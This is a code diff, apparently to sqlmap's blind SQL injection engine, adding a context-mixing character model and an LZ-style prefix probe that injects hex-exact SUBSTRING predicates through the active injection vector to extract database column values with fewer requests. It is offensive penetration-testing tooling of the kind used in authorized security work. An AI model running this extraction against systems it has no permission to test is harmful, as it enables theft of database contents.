@@ -53,6 +53,12 @@ from lib.core.settings import HUFFMAN_PROBE_LIMIT
 from lib.core.settings import HUFFMAN_PRIOR_WEIGHTS
 from lib.core.settings import CATALOG_IDENTIFIERS_PRIOR_PEAK
 from lib.core.settings import DUMP_CHARSET_STABLE_ROWS
+from lib.core.settings import DUMP_CONTEXT_MIX_ALPHA
+from lib.core.settings import DUMP_CONTEXT_ORDER
+from lib.core.settings import DUMP_LZ_HISTORY
+from lib.core.settings import DUMP_LZ_MAX_MISSES
+from lib.core.settings import DUMP_LZ_MAX_VALUE
+from lib.core.settings import DUMP_LZ_MIN_MATCH
 from lib.core.settings import DUMP_MATCH_HISTORY_LIMIT
 from lib.core.settings import DUMP_MATCH_ORDER
 from lib.core.settings import LOW_CARDINALITY_MAX_GUESSES
@@ -351,6 +357,112 @@ def contextWeights(model, prior, order, prefix):
 
     return weights
 
+def _printableAscii(value):
+    return all(32 <= ord(_) < 127 for _ in value)
+
+def _lzPrefixCandidate(values, length=None):
+    """
+    Returns the longest repeated printable-ASCII prefix among recent column values (weighted by how
+    many rows share it), or None. A prefix is only eligible when it occurs at least twice and is
+    shorter than the known cell length.
+    """
+
+    counts = {}
+    for value in values:
+        value = value or ""
+        if not _printableAscii(value):
+            continue
+        limit = min(len(value) - 1, DUMP_LZ_MAX_VALUE)
+        if length is not None:
+            limit = min(limit, length - 1)
+        for size in xrange(DUMP_LZ_MIN_MATCH, limit + 1):
+            prefix = value[:size]
+            counts[prefix] = counts.get(prefix, 0) + 1
+
+    candidates = [(len(prefix) * (count - 1), len(prefix), prefix) for prefix, count in counts.items() if count >= 2]
+    return max(candidates)[2] if candidates else None
+
+def _lzMatchCondition(expressionUnescaped, start, span, literal):
+    """
+    Builds a byte/case-exact SQL predicate saying substring(expr, start, span) == literal, using the
+    DBMS's own <substring> and <hex> query atoms on both sides (so collation/case/representation
+    differences cancel). Returns None when the payload cannot be built safely.
+    """
+
+    if not literal or span <= 0 or start <= 0 or not _printableAscii(literal):
+        return None
+
+    dbms = Backend.getIdentifiedDbms()
+    if not dbms or dbms not in queries:
+        return None
+    root = queries[dbms]
+
+    if "substring" not in root or "hex" not in root:
+        return None
+
+    try:
+        substringQuery = getattr(root.substring, "query", None)
+        hexQuery = getattr(root.hex, "query", None)
+        if not substringQuery or not hexQuery or hexQuery.count("%s") != 1:
+            return None
+
+        quoted = unescaper.escape("'%s'" % literal.replace("'", "''"))
+        substringExpr = substringQuery % (expressionUnescaped, start, span)
+        return "(%s)=(%s)" % (hexQuery % substringExpr, hexQuery % quoted)
+    except Exception:
+        return None
+
+def _probeLzCondition(condition, timeBasedCompare):
+    """
+    Probes a raw SQL boolean condition through the active injection vector. Returns True only on a
+    positive oracle answer; any failure/unsupported context returns False (optimization only).
+    """
+
+    if not condition:
+        return False
+
+    try:
+        techniqueData = getTechniqueData()
+        if techniqueData is None or not techniqueData.get("vector") or INFERENCE_MARKER not in techniqueData.get("vector"):
+            return False
+        forgedQuery = agent.suffixQuery(agent.prefixQuery(techniqueData.vector.replace(INFERENCE_MARKER, condition)))
+        result = Request.queryPage(agent.payload(newValue=forgedQuery), timeBasedCompare=timeBasedCompare, raise404=False)
+        incrementCounter(getTechnique())
+        return bool(result)
+    except Exception:
+        return False
+
+def contextMixLeaves(model, order, prefix):
+    """
+    Hierarchical Dirichlet PPM-style context mixing for per-column dump Huffman trees.
+
+    Starts from the order-0 posterior (online unigram counts + HUFFMAN_PRIOR_WEIGHTS as pseudo-counts)
+    and successively conditions on suffix contexts of length 1..order present in `model`:
+    P_k(s) = (c_k(s) + alpha * P_{k-1}(s)) / (N_k + alpha). Returns a 128-element weight vector
+    directly (all positive by construction, so every byte remains reachable in the Huffman tree).
+    The model is snapshotted under kb.locks.prediction for thread safety.
+    """
+
+    snapshots = {}
+
+    with kb.locks.prediction:
+        for span in xrange(0, min(order, len(prefix)) + 1):
+            key = prefix[-span:] if span else ""
+            snapshots[span] = dict(model.get(key) or ())
+
+    counts = snapshots.get(0) or {}
+    leaves = [counts.get(symbol, 0) + HUFFMAN_PRIOR_WEIGHTS.get(symbol, 1) for symbol in xrange(128)]
+
+    for span in xrange(1, min(order, len(prefix)) + 1):
+        counts = snapshots.get(span) or {}
+        if not counts:
+            continue
+
+        mass = sum(leaves) or 1.0
+        leaves = [counts.get(symbol, 0) + DUMP_CONTEXT_MIX_ALPHA * leaves[symbol] / mass for symbol in xrange(128)]
+
+    return leaves
+
 def valueMatchCondition(expressionUnescaped, value):
     """
     Boolean SQL that is TRUE iff (expressionUnescaped) equals the whole `value` (extracted so far as a
@@ -471,6 +583,14 @@ def recordDumpValue(columnKey, value):
 
         lengths = kb.dumpLengths.setdefault(columnKey, {})
         lengths[len(value)] = lengths.get(len(value), 0) + 1
+
+        if value and len(value) <= DUMP_LZ_MAX_VALUE and _printableAscii(value):
+            lzValues = kb.dumpMatch.setdefault("values", {}).setdefault(columnKey, [])
+            if value in lzValues:
+                lzValues.remove(value)
+            lzValues.append(value)
+            if len(lzValues) > DUMP_LZ_HISTORY:
+                del lzValues[:-DUMP_LZ_HISTORY]
 
         history, table = kb.dumpMatch["history"], kb.dumpMatch["table"]
         if len(history) > DUMP_MATCH_HISTORY_LIMIT:  # Note: plain reset (a sliding window would keep more on huge dumps)
@@ -639,16 +759,18 @@ def bisection(payload, expression, length=None, charsetType=None, firstChar=None
         # Model driving the Huffman set-membership tree. Name enumeration keys on the enumeration context
         # and is seeded with the fingerprinted back-end's identifier prior, so the tree predicts a name
         # from the first character (structured, low-entropy identifiers). A data dump uses a PER-COLUMN
-        # order-0 model: each column learns its own character distribution, so a column restricted to few
-        # characters (hex/uuid, digits, dates, a constant/NULL placeholder) is forced from those alone
-        # (e.g. ~4 requests/char on hex instead of ~6, ~1 on a constant) with no cross-column dilution.
-        # Order 0 needs no sequential prefix, so it works under the position-parallel (per-value) threads
-        # too; a higher-order per-column model was measured to lose to its own cold-start, so order 0 it is.
+        # hierarchical context-mixing model (order-0..DUMP_CONTEXT_ORDER): each column learns its own
+        # character distribution and conditionally refines it from recent-character contexts with
+        # Dirichlet smoothing, so narrow alphabets (hex/uuid, digits, dates) and structured values
+        # (emails, URLs) both approach their conditional entropy without a cold-start penalty (unseen
+        # contexts back off to the unigram prior).
         if kb.partRun in NAME_PREDICTION_CONTEXTS:
             huffmanKey, huffmanOrder = kb.partRun, NAME_MARKOV_ORDER
             huffmanPrior = getHuffmanPrior(NAME_MARKOV_ORDER, CATALOG_IDENTIFIERS_PRIOR_PEAK, Backend.getIdentifiedDbms())
         else:
-            huffmanKey, huffmanOrder, huffmanPrior = columnKey, 0, None
+            huffmanKey = columnKey
+            huffmanOrder = DUMP_CONTEXT_ORDER if columnKey is not None else 0
+            huffmanPrior = None
 
         if isinstance(length, six.string_types) and isDigit(length) or isinstance(length, int):
             length = int(length)
@@ -663,6 +785,33 @@ def bisection(payload, expression, length=None, charsetType=None, firstChar=None
 
         if length and length > MAX_BISECTION_LENGTH:
             length = None
+
+        # LZ-style cross-row prefix reuse (single-threaded boolean data dumps): if recent values of
+        # this column share a repeated prefix (URL base, date framing, ...), confirm it for the current
+        # cell with one hex-exact SQL substring probe and copy it instead of spending requests per
+        # character. A miss costs one probe (and DUMP_LZ_MAX_MISSES of them in a row switch it off for
+        # the column, e.g. where hex representations never match); correctness is unchanged
+        if (dump and not timeBasedCompare and columnKey is not None and not partialValue and not hexEncoded
+                and charsetType is None and not conf.firstChar and not conf.lastChar and not firstChar and not lastChar
+                and (conf.threads or 1) == 1 and not conf.direct and not kb.multiThreadMode
+                and kb.get("partRun") not in NAME_PREDICTION_CONTEXTS and not conf.get("multiBit")
+                and not kb.data.processChar and getTechniqueData() is not None and Backend.getIdentifiedDbms()):
+            with kb.locks.prediction:
+                recentValues = list((kb.dumpMatch.get("values") or {}).get(columnKey) or ())
+                misses = kb.dumpMatch.setdefault("misses", {})
+            if recentValues and misses.get(columnKey, 0) < DUMP_LZ_MAX_MISSES:
+                cellLength = length if isinstance(length, int) else None
+                prefixCandidate = _lzPrefixCandidate(recentValues, cellLength)
+                if prefixCandidate:
+                    condition = _lzMatchCondition(expressionUnescaped, 1, len(prefixCandidate), prefixCandidate)
+                    if _probeLzCondition(condition, timeBasedCompare):
+                        misses[columnKey] = 0
+                        partialValue = prefixCandidate
+                        firstChar = len(prefixCandidate)
+                        if cellLength is not None:
+                            length = cellLength - firstChar
+                    else:
+                        misses[columnKey] = misses.get(columnKey, 0) + 1
 
         showEta = conf.eta and isinstance(length, int)
 
@@ -842,9 +991,18 @@ def bisection(payload, expression, length=None, charsetType=None, firstChar=None
             # first character); order 0 collapses to the classic single-context adaptive model. Retrieval
             # is correct regardless of the weights (the tree spans the whole range plus an ESCAPE leaf), so
             # the model - even raced under threads - only ever affects speed, never the returned value.
+            contextMix = huffmanPrior is None and huffmanOrder > 0
             context = partialValue[-huffmanOrder:] if huffmanOrder > 0 else ""
-            weights = contextWeights(model, huffmanPrior, huffmanOrder, partialValue)
-            leaves = [weights.get(_, 0) + HUFFMAN_PRIOR_WEIGHTS.get(_, 1) for _ in xrange(128)]
+
+            if contextMix:
+                weights = {}
+                leaves = contextMixLeaves(model, huffmanOrder, partialValue)
+                contextsToUpdate = [""] + [partialValue[-span:] for span in xrange(1, min(huffmanOrder, len(partialValue)) + 1)]
+            else:
+                weights = contextWeights(model, huffmanPrior, huffmanOrder, partialValue)
+                leaves = [weights.get(_, 0) + HUFFMAN_PRIOR_WEIGHTS.get(_, 1) for _ in xrange(128)]
+                contextsToUpdate = [context]
+
             predicted = None
 
             # Sequential dump retrieval only. End-of-string hazard: probability that the value ends at this
@@ -952,7 +1110,8 @@ def bisection(payload, expression, length=None, charsetType=None, firstChar=None
                 learnMatch(predicted, value)
 
                 with kb.locks.prediction:
-                    model.setdefault(context, {})[ESCAPE] = model.setdefault(context, {}).get(ESCAPE, 0) + 1
+                    for updateContext in contextsToUpdate:
+                        model.setdefault(updateContext, {})[ESCAPE] = model.setdefault(updateContext, {}).get(ESCAPE, 0) + 1
                 return _HUFFMAN_FALLBACK
 
             learnMatch(predicted, value)
@@ -981,7 +1140,8 @@ def bisection(payload, expression, length=None, charsetType=None, firstChar=None
                     return _HUFFMAN_FALLBACK
 
             with kb.locks.prediction:
-                model.setdefault(context, {})[value] = model.setdefault(context, {}).get(value, 0) + 1
+                for updateContext in contextsToUpdate:
+                    model.setdefault(updateContext, {})[value] = model.setdefault(updateContext, {}).get(value, 0) + 1
             return decodeIntToUnicode(value)
 
         def getChar(idx, charTbl=None, continuousOrder=True, expand=charsetType is None, shiftTable=None, retried=None, restricted=False):
